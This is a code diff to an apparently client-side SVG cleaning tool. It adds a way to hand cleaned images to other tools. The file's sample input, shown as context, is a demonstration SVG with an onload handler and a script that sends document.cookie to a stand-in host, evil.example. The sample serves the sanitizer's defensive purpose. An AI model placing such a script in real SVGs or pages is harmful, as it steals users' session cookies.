@@ -1,9 +1,11 @@
 "use client";
 
+import { useState } from "react";
 import { Alert, Panel, ResultSlab, TransformTool } from "@toolwright/ui";
 import { describeRemoved, reportLines } from "@toolwright/core/svg-report";
 import { sanitizeSvg } from "../../shared/svg-sanitize";
 import { SvgPreview } from "../../shared/svg-preview";
+import { ContinueWithImage, ImageHandoffBanner, useImageHandoff } from "../../shared/image-handoff-ui";
 
 const SAMPLE = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100" onload="alert('hi')">
   <script>fetch("https://evil.example/steal?c=" + document.cookie)</script>
@@ -38,17 +40,26 @@ function Report({ input, output }: { input: string; output: string }) {
       <Panel title="Cleaned picture">
         <SvgPreview svg={output} label="The cleaned SVG" />
       </Panel>
+      <ContinueWithImage
+        items={[{ name: "clean.svg", bytes: new TextEncoder().encode(output), mime: "image/svg+xml" }]}
+      />
     </div>
   );
 }
 
 export default function Tool() {
+  const [initialSvg, setInitialSvg] = useState<string | undefined>(undefined);
+  const handoff = useImageHandoff(([incoming]) => {
+    if (incoming) void incoming.text().then(setInitialSvg);
+  });
   return (
     <div className="flex flex-col gap-5">
+      <ImageHandoffBanner state={handoff} onClear={() => setInitialSvg("")} />
       <Alert tone="info" title="How it works">
         Scripts, event handlers, embedded pages, links to other sites and external styles are removed. Ordinary drawing content is kept. The file is cleaned in this tab and never uploaded.
       </Alert>
       <TransformTool
+        initialInput={initialSvg}
         transform={(input) => sanitizeSvg(input)}
         inputLabel="SVG to clean"
         outputLabel="Cleaned SVG"
